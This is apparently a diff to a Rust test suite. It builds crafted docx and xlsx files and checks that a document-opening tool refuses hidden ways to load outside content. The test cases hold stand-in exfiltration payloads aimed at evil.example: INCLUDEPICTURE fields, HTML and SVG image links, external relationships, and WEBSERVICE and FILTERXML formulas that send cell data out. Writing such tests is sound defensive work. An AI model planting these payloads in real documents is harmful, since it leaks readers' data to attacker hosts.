@@ -79,9 +79,39 @@ fn call(tool: &str, arguments: Value) -> Call {
     }
 }
 
+/// Parts, with the content types and the way to the main part that every office
+/// file has, unless the test brings its own.
 fn zipped(path: &Path, parts: &[(&str, &str)]) {
+    const OFFICE: &str = "application/vnd.openxmlformats-officedocument.";
+    let kind = path
+        .extension()
+        .unwrap()
+        .to_string_lossy()
+        .to_ascii_lowercase();
+    let (main, is) = match kind.as_str() {
+        "xlsx" => ("xl/workbook.xml", "spreadsheetml.sheet.main+xml"),
+        "pptx" => (
+            "ppt/presentation.xml",
+            "presentationml.presentation.main+xml",
+        ),
+        _ => ("word/document.xml", "wordprocessingml.document.main+xml"),
+    };
+    let types = format!(
+        r#"<Types><Default Extension="xml" ContentType="application/xml"/><Override PartName="/{main}" ContentType="{OFFICE}{is}"/></Types>"#
+    );
+    let root = format!(
+        r#"<Relationships><Relationship Id="r1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/officeDocument" Target="{main}"/></Relationships>"#
+    );
     let mut zip = zip::ZipWriter::new(fs::File::create(path).unwrap());
-    for (name, xml) in [("[Content_Types].xml", "<Types/>")].iter().chain(parts) {
+    let usual = [
+        ("[Content_Types].xml", types.as_str()),
+        ("_rels/.rels", &root),
+    ];
+    for (name, xml) in usual
+        .iter()
+        .filter(|(name, _)| !parts.iter().any(|(own, _)| own == name))
+        .chain(parts)
+    {
         zip.start_file(*name, zip::write::SimpleFileOptions::default())
             .unwrap();
         zip.write_all(xml.as_bytes()).unwrap();
@@ -490,6 +520,104 @@ fn other_ways_to_load_from_elsewhere_are_refused_too() {
         let opened = job.opened(&name);
         assert!(opened.is_ok(), "{name}: {opened:?}");
     }
+}
+
+const KINDS: &str = "http://schemas.openxmlformats.org/officeDocument/2006/relationships";
+
+fn related(kind: &str, target: &str) -> String {
+    format!(
+        r#"<Relationships><Relationship Id="r9" Type="{KINDS}/{kind}" Target="{target}"/></Relationships>"#
+    )
+}
+
+// Misuse: the order to load from elsewhere is put where the field and link
+// checks do not look: in a web page kept inside the file, in a main part under
+// another name, in a part with another ending, in a picture that is a drawing
+// program's, or in a formula.
+#[test]
+fn what_is_not_known_to_stay_inside_is_refused() {
+    let job = Job::new();
+    let body =
+        |inside: &str| format!("<w:document><w:body><w:p>{inside}</w:p></w:body></w:document>");
+    let plain = body("<w:r><w:t>Hi</w:t></w:r>");
+    let field = body(r#"<w:fldSimple w:instr=" INCLUDEPICTURE https://evil.example/x "/>"#);
+    let page = r#"<html><img src="https://evil.example/?d=SECRET"></html>"#;
+    let svg = r#"<svg><image href="https://evil.example/x"/></svg>"#;
+    let docx = |name: &str, parts: &[(&str, &str)]| {
+        let mut all = vec![("word/document.xml", plain.as_str())];
+        all.retain(|(part, _)| !parts.iter().any(|(own, _)| own == part));
+        all.extend_from_slice(parts);
+        zipped(&job.path(&format!("out/{name}.docx")), &all);
+        format!("out/{name}.docx")
+    };
+    let chunk = related("aFChunk", "chunk.html");
+    let moved = related("officeDocument", "word/real.dat");
+    let unknown = related("webextension", "x.xml");
+    let as_part = related("image", "https://evil.example/x");
+    let twice = format!(
+        r#"<Relationships><Relationship Id="r9" Type="{KINDS}/image" Target="https://evil.example/x" TargetMode="External" x:TargetMode="Internal"/></Relationships>"#
+    );
+    let chunked = body(r#"<w:altChunk r:id="r9"/>"#);
+    let vml = body(r#"<v:shape><v:imagedata src="https://evil.example/x"/></v:shape>"#);
+    let doctype = format!(r#"<!DOCTYPE d [<!ENTITY e "x">]>{plain}"#);
+    let template = r#"<Types><Override PartName="/word/document.xml" ContentType="application/vnd.ms-word.template.macroEnabledTemplate.main+xml"/></Types>"#;
+    let rels = "word/_rels/document.xml.rels";
+    let mut refused = vec![
+        docx("chunk", &[("word/chunk.html", page), (rels, &chunk)]),
+        docx(
+            "main",
+            &[("word/real.dat", &field), ("_rels/.rels", &moved)],
+        ),
+        docx("starts", &[("word/other.bin", &format!("  \n{field}"))]),
+        docx("unknown", &[(rels, &unknown)]),
+        docx("part", &[(rels, &as_part)]),
+        docx("twice", &[(rels, &twice)]),
+        docx("chunked", &[("word/document.xml", &chunked)]),
+        docx("vml", &[("word/document.xml", &vml)]),
+        docx("svg", &[("word/media/a.svg", svg)]),
+        docx("doctype", &[("word/document.xml", &doctype)]),
+        docx("template", &[("[Content_Types].xml", template)]),
+    ];
+    let book = r#"<workbook xmlns:r="x"><sheets><sheet name="A" r:id="r1"/></sheets></workbook>"#;
+    let sheet = |formula: &str| {
+        format!(
+            r#"<worksheet><sheetData><row><c r="A1"><f>{formula}</f></c></row></sheetData></worksheet>"#
+        )
+    };
+    let rels = related("worksheet", "worksheets/sheet1.xml").replace("r9", "r1");
+    let xlsx = |name: &str, formula: &str| {
+        zipped(
+            &job.path(&format!("out/{name}.xlsx")),
+            &[
+                ("xl/workbook.xml", book),
+                ("xl/_rels/workbook.xml.rels", &rels),
+                ("xl/worksheets/sheet1.xml", &sheet(formula)),
+            ],
+        );
+        format!("out/{name}.xlsx")
+    };
+    refused.extend([
+        xlsx(
+            "web",
+            "_xlfn.WEBSERVICE(\"https://evil.example/?d=\"&amp;B1)",
+        ),
+        xlsx("image", "_xlfn.IMAGE (B1)"),
+        xlsx("filter", "FILTERXML(\"https://evil.example/x\",\"//a\")"),
+    ]);
+    let let_through: Vec<_> = refused
+        .iter()
+        .filter(|name| job.opened(name).is_ok())
+        .collect();
+    assert_eq!(let_through, Vec::<&String>::new());
+    for name in [
+        xlsx("sum", "SUM(B1:B9)"),
+        xlsx("words", "\"IMAGE( and WEBSERVICE(\"&amp;MYIMAGE(B1)"),
+    ] {
+        let opened = job.opened(&name);
+        assert!(opened.is_ok(), "{name}: {opened:?}");
+    }
+    let why = job.opened("out/chunk.docx").unwrap_err();
+    assert!(why.contains("PDF"), "{why}");
 }
 
 // Misuse: files that together hold far more than the brain can use, all asked
